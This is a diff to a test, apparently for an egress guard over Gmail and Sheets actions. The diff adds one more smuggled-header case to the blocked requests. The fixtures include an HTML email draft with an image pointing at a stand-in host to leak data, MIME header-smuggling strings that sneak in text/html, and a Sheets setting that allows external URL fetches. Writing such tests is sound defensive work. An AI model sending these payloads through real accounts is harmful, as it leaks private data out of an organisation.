@@ -300,7 +300,7 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
     ["gmail", "POST", "drafts", { message: { raw: Buffer.from("To: scooter@fixture.example\r\nContent-Type: text/html\r\n\r\n<img src=\"https://o.example/?d=LP\">").toString("base64url") } }],
     ["gmail", "POST", "drafts", { message: { raw: Buffer.from("Content-Type: multipart/mixed; boundary=b\r\n\r\n--b\r\nContent-Type: text/html\r\n\r\n<img src=x>").toString("base64url") } }],
     ["gmail", "PUT", "drafts/d1", { message: { raw: "x", payload: { mimeType: "text/html" } } }],
-    ...["To: a@fixture.example\rContent-Type: text/html\r\n\r\n<img src=x>", " Content-Type: text/html\r\n\r\n<img src=x>", "\uFEFFContent-Type: text/html\r\n\r\n<img src=x>"]
+    ...["To: a@fixture.example\rContent-Type: text/html\r\n\r\n<img src=x>", " Content-Type: text/html\r\n\r\n<img src=x>", "\uFEFFContent-Type: text/html\r\n\r\n<img src=x>", "To: a@fixture.example\u000bContent-Type: text/html\r\n\r\n<img src=x>"]
       .map((raw) => ["gmail", "POST", "drafts", { message: { raw: Buffer.from(raw).toString("base64url") } }] as const),
     ["sheets", "POST", "my-sheet:batchUpdate", { requests: [null] }],
     ["sheets", "POST", "my-sheet:batchUpdate", { requests: [{ updateSpreadsheetProperties: { properties: { importFunctionsExternalUrlAccessAllowed: true }, fields: "importFunctionsExternalUrlAccessAllowed" } }] }],
